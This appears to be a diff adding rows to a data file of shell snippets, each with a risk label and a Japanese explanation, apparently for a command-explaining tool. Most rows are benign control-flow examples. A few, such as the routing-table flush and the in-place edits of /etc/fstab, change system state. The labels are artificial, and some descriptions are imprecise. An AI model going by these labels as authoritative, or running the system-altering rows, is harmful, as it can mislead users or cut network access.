+exec ls	read	今のシェルを次のコマンドに置き換える（終わっても、元のシェルには戻らない）		> 今いるディレクトリの一覧を表示する
+exec > a.txt	change	このシェルの、入力や出力の行き先を変える。出力は `a.txt` に書き込む（元の中身は消える）	
+. ./b.sh	maybe	`./b.sh` に書いたコマンドを、別のシェルを始めずに、今のシェルで実行する（中で決めた変数や設定が残る）	
+if [ "$a" = "" ]; then ls; fi	read	条件によって、することを分ける		> `"$a"` が `""` と同じ文字であるとき | >> 今いるディレクトリの一覧を表示する
+if [ $a -ge 1 -a $b -le 2 ]; then ls; fi	read	条件によって、することを分ける		> `$a` が `1` 以上である、かつ、`$b` が `2` 以下であるとき | >> 今いるディレクトリの一覧を表示する
+if [ -e a -o ! -e b ]; then ls; fi	read	条件によって、することを分ける		> `a` が存在する、または、`b` が存在しないとき | >> 今いるディレクトリの一覧を表示する
+if [ "$(id -u)" -ne 0 ]; then exit 1; fi	shell	条件によって、することを分ける		> 管理者（root）で動かしていないとき | >> 自分のユーザー番号を表示する | >> スクリプトを終える（失敗を表す `1` を返す）
+if [ "$(id -u)" != 0 ]; then exit 1; fi	shell	条件によって、することを分ける		> 管理者（root）で動かしていないとき | >> 自分のユーザー番号を表示する | >> スクリプトを終える（失敗を表す `1` を返す）
+while [ $# -gt 0 ]; do shift; done	shell	受け取った引数の数（`$#`）が `0` より大きい間、次を繰り返す		> スクリプトや関数の引数を 1 つ分、前にずらす（前の分はなくなる）
+while getopts "ab:" o; do echo $o; done	shell	渡されたオプションを 1 つずつ変数 `o` に入れて、次を繰り返す		> 変数 `o` の値を表示する
+while sleep 1; do ls; done	read	条件のコマンドが成功する間、繰り返す		> `1` 秒待つ | > 今いるディレクトリの一覧を表示する
+while (( i-- > 0 )); do ls; done	read	条件のコマンドが成功する間、繰り返す		> `i-- > 0` を計算する | > 今いるディレクトリの一覧を表示する
+let i=i+1	shell	変数 `i` を、`i+1` を計算した結果にする	
+i=$((i + 1))	-	変数 `i` を `i + 1` の計算の結果にする	
+((i++))	-	変数 `i` を 1 増やす	
+if ! [ -f a -a -f b ]; then id; fi	read	条件によって、することを分ける		> 「`a` が普通のファイルとして存在する、かつ、`b` が普通のファイルとして存在する」が成り立たないとき | >> 自分の、ユーザーとグループの番号と名前を表示する
+if ! [ -f a ] && [ -f b ]; then id; fi	read	条件によって、することを分ける		> `a` が普通のファイルとして存在しない、かつ、`b` が普通のファイルとして存在するとき | >> 自分の、ユーザーとグループの番号と名前を表示する
+if ! { [ -f a ] || [ -f b ]; }; then id; fi	read	条件によって、することを分ける		> 「`a` が普通のファイルとして存在する、または、`b` が普通のファイルとして存在する」が成り立たないとき | >> 自分の、ユーザーとグループの番号と名前を表示する
+if ! ([ -f a ] && [ -f b ]); then id; fi	read	条件によって、することを分ける		> 「`a` が普通のファイルとして存在する、かつ、`b` が普通のファイルとして存在する」が成り立たないとき | >> 自分の、ユーザーとグループの番号と名前を表示する
+until [ -f a ] && [ -f b ]; do ls; done	read	`a` が普通のファイルとして存在する、かつ、`b` が普通のファイルとして存在する状態になるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する
+until [ -f a -o -f b ]; do ls; done	read	`a` が普通のファイルとして存在する、または、`b` が普通のファイルとして存在する状態になるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する
+until [[ -f a || -f b ]]; do ls; done	read	`a` が普通のファイルとして存在する、または、`b` が普通のファイルとして存在する状態になるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する
+while ! [ -f a ] || [ -f b ]; do ls; done	read	`a` が普通のファイルとして存在しない、または、`b` が普通のファイルとして存在する間、次を繰り返す		> 今いるディレクトリの一覧を表示する
+until ! [ -f a ]; do ls; done	read	`a` が普通のファイルとして存在しない状態になるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する
+until (( x > 3 )); do ls; done	read	`x > 3` が成り立つ状態になるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する
+while ! (( x > 3 )); do ls; done	read	`x > 3` が成り立たない間、次を繰り返す		> 今いるディレクトリの一覧を表示する
+until (( x )); do ls; done	read	`x` が 0 ではない状態になるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する
+[[ -f a && -f b ]] || ls	read	`a` が普通のファイルとして存在する、かつ、`b` が普通のファイルとして存在するかを調べる | 今いるディレクトリの一覧を表示する	
+! [ -f a ] && ls	read	成功と失敗を逆にして、`a` が普通のファイルとして存在するかを調べる | 今いるディレクトリの一覧を表示する	
+! [ -f a ] || ls	read	成功と失敗を逆にして、`a` が普通のファイルとして存在するかを調べる | 今いるディレクトリの一覧を表示する	
+! grep a b && ls	read	成功と失敗を逆にして、`b` から、`a` を含む行を選んで表示する | 今いるディレクトリの一覧を表示する	
+grep a b || ls	read	`b` から、`a` を含む行を選んで表示する | 今いるディレクトリの一覧を表示する	
+[ -f a ] && ls && pwd	read	`a` が普通のファイルとして存在するかを調べる | 今いるディレクトリの一覧を表示する | 今いるディレクトリの場所を表示する	
+[ -f a ] || ls || pwd	read	`a` が普通のファイルとして存在するかを調べる | 今いるディレクトリの一覧を表示する | 今いるディレクトリの場所を表示する	
+[ -f a ] || ls && pwd	read	`a` が普通のファイルとして存在するかを調べる | 今いるディレクトリの一覧を表示する | 今いるディレクトリの場所を表示する	
+[ -f a ] && ls || pwd && id	read	`a` が普通のファイルとして存在するかを調べる | 今いるディレクトリの一覧を表示する | 今いるディレクトリの場所を表示する | 自分の、ユーザーとグループの番号と名前を表示する	
+[ -f a ] && [ -f b ] && ls	read	`a` が普通のファイルとして存在するかを調べる | `b` が普通のファイルとして存在するかを調べる | 今いるディレクトリの一覧を表示する	
+[ -f a ] || [ -f b ] || ls	read	`a` が普通のファイルとして存在するかを調べる | `b` が普通のファイルとして存在するかを調べる | 今いるディレクトリの一覧を表示する	
+[ -f a ] && ! [ -f b ] && ls	read	`a` が普通のファイルとして存在するかを調べる | 成功と失敗を逆にして、`b` が普通のファイルとして存在するかを調べる | 今いるディレクトリの一覧を表示する	
+[ -f a ] && [ -f b ] || ls	read	`a` が普通のファイルとして存在するかを調べる | `b` が普通のファイルとして存在するかを調べる | 今いるディレクトリの一覧を表示する	
+for ((;;)); do ls; done	read	止めるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する
+while ((1)); do ls; done	read	止めるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する
+while ((0)); do ls; done	read	条件がいつも成り立たないので、中は 1 回も動かない		> 今いるディレクトリの一覧を表示する
+while [ 1 ]; do ls; done	read	止めるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する
+while [[ 1 ]]; do ls; done	read	止めるまで、次を繰り返す		> 今いるディレクトリの一覧を表示する
+while false; do ls; done	read	条件がいつも成り立たないので、中は 1 回も動かない		> 今いるディレクトリの一覧を表示する
+until true; do ls; done	read	条件がいつも成り立たないので、中は 1 回も動かない		> 今いるディレクトリの一覧を表示する
+if [ 1 ]; then ls; fi	read	条件によって、することを分ける		> `1` が空の文字ではないとき | >> 今いるディレクトリの一覧を表示する
+if [ a ]; then ls; fi	read	条件によって、することを分ける		> `a` が空の文字ではないとき | >> 今いるディレクトリの一覧を表示する
+if [ $a ]; then ls; fi	read	条件によって、することを分ける		> `$a` が空の文字ではないとき | >> 今いるディレクトリの一覧を表示する
+if [ "$a" ]; then ls; fi	read	条件によって、することを分ける		> `"$a"` が空の文字ではないとき | >> 今いるディレクトリの一覧を表示する
+if [ ! "$a" ]; then ls; fi	read	条件によって、することを分ける		> `"$a"` が空の文字であるとき | >> 今いるディレクトリの一覧を表示する
+if [[ -z $a || -z $b ]]; then ls; fi	read	条件によって、することを分ける		> `$a` が空の文字である、または、`$b` が空の文字であるとき | >> 今いるディレクトリの一覧を表示する
+if [[ ! ( -f a && -f b ) ]]; then ls; fi	read	条件によって、することを分ける		> 「`a` が普通のファイルとして存在する、かつ、`b` が普通のファイルとして存在する」が成り立たないとき | >> 今いるディレクトリの一覧を表示する
+if [ -t 0 ]; then ls; fi	read	条件によって、することを分ける		> `0` 番の入出力が端末につながっているとき | >> 今いるディレクトリの一覧を表示する
+if [ a -nt b ]; then ls; fi	read	条件によって、することを分ける		> `a` が `b` より新しいとき | >> 今いるディレクトリの一覧を表示する
+if [ "$a" \< b ]; then ls; fi	read	条件によって、することを分ける		> `"$a"` が `b` より辞書の順で前であるとき | >> 今いるディレクトリの一覧を表示する
+if (( a == 1 )); then ls; elif (( a == 2 )); then pwd; else id; fi	read	条件によって、することを分ける		> `a == 1` が成り立つとき | >> 今いるディレクトリの一覧を表示する | > そうでなく、`a == 2` が成り立つとき | >> 今いるディレクトリの場所を表示する | > どれでもないとき | >> 自分の、ユーザーとグループの番号と名前を表示する
+if [ $a -eq 1 ]; then ls; elif ls; then pwd; elif [ $b = c ]; then id; fi	read	条件によって、することを分ける		> `$a` が `1` と等しい数であるとき | >> 今いるディレクトリの一覧を表示する | > そうでなく、次の条件が成り立つとき | >> 今いるディレクトリの一覧を表示する | >> 今いるディレクトリの場所を表示する | > そうでなく、`$b` が `c` と同じ文字であるとき | >> 自分の、ユーザーとグループの番号と名前を表示する
+case $a in "") ls;; esac	read	変数 `a` の値によって、することを分ける		> `""` に合うとき | >> 今いるディレクトリの一覧を表示する
+case $a in [0-9]*) ls;; ?) pwd;; a*b) id;; esac	read	変数 `a` の値によって、することを分ける		> `[0-9]*` に合うとき | >> 今いるディレクトリの一覧を表示する | > `?` に合うとき | >> 今いるディレクトリの場所を表示する | > `a*b` に合うとき | >> 自分の、ユーザーとグループの番号と名前を表示する
+case "$1-$2" in a-b) ls;; esac	read	`"$1-$2"` によって、することを分ける		> `a-b` に合うとき | >> 今いるディレクトリの一覧を表示する
+case $a in a) ;; b) ls;; esac	read	変数 `a` の値によって、することを分ける		> `a` に合うとき | > `b` に合うとき | >> 今いるディレクトリの一覧を表示する
+case $(uname) in Linux) ls;; esac	read	`uname` の出力によって、することを分ける		> OS の名前や版などを表示する | > `Linux` に合うとき | >> 今いるディレクトリの一覧を表示する
+while read a; do ls; done	shell	入力を 1 行ずつ変数 `a` に入れて、次を繰り返す		> 今いるディレクトリの一覧を表示する
+read a	shell	入力を 1 行読んで、変数 `a` に入れる	
+read -p "x? " a	shell	`x? ` と表示し、入力を 1 行読んで、変数 `a` に入れる	
+read -s p	shell	入力を 1 行読んで、変数 `p` に入れる（打った文字は画面に出さない）	
+break 2	shell	外側に向かって `2` つ分の繰り返しをやめる	
+continue 2	shell	外側に向かって `2` つ目の繰り返しの、次の回に進む	
+for f in a b; do for g in c d; do break 2; done; done	shell	for の行に書いた `a`、`b` を 1 つずつ変数 `f` に入れて、次を繰り返す		> for の行に書いた `c`、`d` を 1 つずつ変数 `g` に入れて、次を繰り返す | >> 外側に向かって `2` つ分の繰り返しをやめる
+while true; do read a || break; done	shell	止めるまで、次を繰り返す		> 入力を 1 行読んで、変数 `a` に入れる | > 繰り返しを途中でやめる
+while read a || [ -n "$a" ]; do ls; done < b	shell	条件のコマンドが成功する間、繰り返す		> 入力を 1 行読んで、変数 `a` に入れる | > `"$a"` が空の文字ではないかを調べる | > 今いるディレクトリの一覧を表示する
+for f in "$dir"/*; do ls; done	read	`"$dir"/*` に合うファイルを 1 つずつ変数 `f` に入れて、次を繰り返す		> 今いるディレクトリの一覧を表示する
+for f in "${a[@]}"; do ls; done	read	配列 `a` の要素を 1 つずつ変数 `f` に入れて、次を繰り返す		> 今いるディレクトリの一覧を表示する
+for f in ${!a[@]}; do ls; done	read	配列 `a` の番号や名前を 1 つずつ変数 `f` に入れて、次を繰り返す		> 今いるディレクトリの一覧を表示する
+for f in $*; do ls; done	read	受け取った引数（`$*`）を 1 つずつ変数 `f` に入れて、次を繰り返す		> 今いるディレクトリの一覧を表示する
+for f in "$*"; do ls; done	read	受け取った引数（`"$*"`）を 1 つずつ変数 `f` に入れて、次を繰り返す		> 今いるディレクトリの一覧を表示する
+for f in "$a"; do ls; done	read	`"$a"` を 1 つずつ変数 `f` に入れて、次を繰り返す		> 今いるディレクトリの一覧を表示する
+for f in $a; do ls; done	read	`$a` を 1 つずつ変数 `f` に入れて、次を繰り返す		> 今いるディレクトリの一覧を表示する
+for f in $(cat a); do ls; done	read	コマンド `cat a` の出力を 1 つずつ変数 `f` に入れて、次を繰り返す		> `a` の中身を出力する | > 今いるディレクトリの一覧を表示する
+for f in {a,b}{1,2}; do ls; done	read	`{a,b}{1,2}` を 1 つずつ変数 `f` に入れて、次を繰り返す		> 今いるディレクトリの一覧を表示する
+for f in {10..1}; do ls; done	read	`10` から `1` までの数を 1 つずつ変数 `f` に入れて、次を繰り返す		> 今いるディレクトリの一覧を表示する
+for f in {0..10..2}; do ls; done	read	`0` から `10` までの、2 つおきの数を 1 つずつ変数 `f` に入れて、次を繰り返す		> 今いるディレクトリの一覧を表示する
+for f in $(seq 10 -1 1); do ls; done	read	コマンド `seq 10 -1 1` の出力を 1 つずつ変数 `f` に入れて、次を繰り返す		> `10` から `1` まで、`-1` ずつ変えて数を表示する | > 今いるディレクトリの一覧を表示する
+for ((i=10;i>0;i--)); do ls; done	read	`i=10;i>0;i--` の計算に従って、次を繰り返す		> 今いるディレクトリの一覧を表示する
+for ((i=0,j=1;i<3;i++,j--)); do ls; done	read	`i=0,j=1;i<3;i++,j--` の計算に従って、次を繰り返す		> 今いるディレクトリの一覧を表示する
+f() ( ls )\nf	read	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす		> 今いるディレクトリの一覧を表示する
+f() { ls; } > a\nf a b	change	関数 `f` を作る（名前を打つと、次が動く）。動かしたときに、出力は `a` に書き込む（元の中身は消える） | 関数 `f` を動かす（`$1` に `a`、`$2` に `b` を渡す）		> 今いるディレクトリの一覧を表示する
+f() { return; }\nf || ls	shell	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす | 今いるディレクトリの一覧を表示する		> 関数を終えて、呼んだ所に戻る
+exit "$x"	shell	スクリプトを終える（結果として `"$x"` を返す）	
+exit 256	shell	スクリプトを終える（255 より大きいので、`256` ではなく、256 で割った余りの 0 を返す。成功を表す）	
+exit 1 2	shell	スクリプトを終える（失敗を表す `1` を返す）	pitfall `2` は余分な引数で、無視されるか、エラーになります
+exit -1	maybe	スクリプトを終える	
+return	shell	関数を終えて、呼んだ所に戻る	
+trap '' INT	shell	Ctrl+C で止められたときに、何もしないようにする（無視する）	
+trap 'echo x; exit 1' INT TERM	shell	Ctrl+C で止められたときか、終わるように頼まれたとき（TERM）に、次のコマンドを実行するようにする		> `x` と表示する | > スクリプトを終える（失敗を表す `1` を返す）
+wait $!	shell	最後に裏で動かしたコマンドが終わるまで待つ	
+wait -n	shell	裏で動いているジョブのうち、どれか 1 つが終わるまで待つ	
+ls | while read a; do exit 1; done	shell	今いるディレクトリの一覧を表示する | ファイルの一覧を 1 行ずつ変数 `a` に入れて、次を繰り返す		> パイプのこの部分だけを終える（失敗を表す `1` を返す）
+(exit 1)	shell	( ) の中を、別のシェルで実行する（中で移った場所や変えた変数は、外に残らない）		> ( ) の中だけを終える（失敗を表す `1` を返す）
+$(ls)	maybe	次のコマンドの出力を、コマンドとして実行する	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください	> 今いるディレクトリの一覧を表示する
+a=$(ls)	read	変数 `a` を `ls` の出力にする		> 今いるディレクトリの一覧を表示する
+a=$(ls) || exit 1	shell	変数 `a` を `ls` の出力にする | スクリプトを終える（失敗を表す `1` を返す）		> 今いるディレクトリの一覧を表示する
+local a=1	shell	関数の中だけで使う変数 `a` を `1` にする	
+unset a	shell	変数 `a` を消す	
+shift 2	shell	スクリプトや関数の引数を `2` つ分、前にずらす（前の分はなくなる）	
+ls && { pwd; id; } || exit	shell	今いるディレクトリの一覧を表示する | 次をまとめて実行する | スクリプトを終える		> 今いるディレクトリの場所を表示する | > 自分の、ユーザーとグループの番号と名前を表示する
+{ ls || pwd; } && id	read	次をまとめて実行する | 自分の、ユーザーとグループの番号と名前を表示する		> 今いるディレクトリの一覧を表示する | > 今いるディレクトリの場所を表示する
+(ls; exit 1) || pwd	shell	( ) の中を、別のシェルで実行する（中で移った場所や変えた変数は、外に残らない） | 今いるディレクトリの場所を表示する		> 今いるディレクトリの一覧を表示する | > ( ) の中だけを終える（失敗を表す `1` を返す）
+if ! [ -f a -a -f b ]; then ls; fi	read	条件によって、することを分ける		> 「`a` が普通のファイルとして存在する、かつ、`b` が普通のファイルとして存在する」が成り立たないとき | >> 今いるディレクトリの一覧を表示する
+read -p "OK? " a	shell	`OK? ` と表示し、入力を 1 行読んで、変数 `a` に入れる	
+read -p "続けますか? " a	shell	`続けますか? ` と表示し、入力を 1 行読んで、変数 `a` に入れる	
+read -r -p "Continue? [y/N] " a	shell	`Continue? [y/N] ` と表示し、入力を 1 行読んで、変数 `a` に入れる	
+read -rp "OK?" a	shell	`OK?` と表示し、入力を 1 行読んで、変数 `a` に入れる	
+read -q "a?OK "	shell	`OK ` と表示し、y か n の 1 文字を読む（y なら成功、ほかは失敗）。結果は変数 `a` に入れる	
+read "a?OK "	shell	`OK ` と表示し、1 行読んで、変数 `a` に入れる	
+#!/bin/zsh\nread -p "OK? " a	shell	空白と表示し、1 行読んで、変数 `OK`、`a` に入れる	
+if ! [ -f a ]; then exit; fi	shell	条件によって、することを分ける		> `a` が普通のファイルとして存在しないとき | >> スクリプトを終える
+[ -f a ] && (cd x && exit 2)	shell	`a` が普通のファイルとして存在するかを調べる | ( ) の中を、別のシェルで実行する（中で移った場所や変えた変数は、外に残らない）		> `x` に移る | > ( ) の中だけを終える（失敗を表す `2` を返す）
+a=$(ls; exit 3)	shell	変数 `a` を `ls; exit 3` の出力にする		> 今いるディレクトリの一覧を表示する | > $( ) の中だけを終える（失敗を表す `3` を返す）
+bash -c "exit 3"	shell	新しいシェルで、スクリプトを終える（失敗を表す `3` を返す）	
+f() { exit 1; }; (f)	shell	関数 `f` を作る（名前を打つと、次が動く） | ( ) の中を、別のシェルで実行する（中で移った場所や変えた変数は、外に残らない）		> スクリプトを終える（失敗を表す `1` を返す） | > 関数 `f` を動かす
+for i in; do ls; done	read	並べるものがないので、中は 1 回も動かない		> 今いるディレクトリの一覧を表示する
+for ((i=0;;i++)); do ls; done	read	`i=0` を計算してから、止めるまで、次を繰り返す（1 回ごとに `i++` を計算する）		> 今いるディレクトリの一覧を表示する
+ruby -i.bak -pe a /etc/fstab	change	`/etc/fstab` の行ごとに Ruby の `a` を動かして、ファイルを直接書き換える（元のファイルは、末尾に `.bak` を付けて残す）	
+perl -i.bak -pe a /etc/fstab	change	`/etc/fstab` の行ごとに Perl の `a` を動かして、ファイルを直接書き換える	
+ruby -pi -e a b	change	`b` の行ごとに Ruby の `a` を動かして、ファイルを直接書き換える	
+perl -i.bak -pe a b	change	`b` の行ごとに Perl の `a` を動かして、ファイルを直接書き換える	
+ip r f table main	change	経路（どこへ送るか）をすべて消す（`table` `main`）	danger 離れた所からつないでいると、つながらなくなることがあります
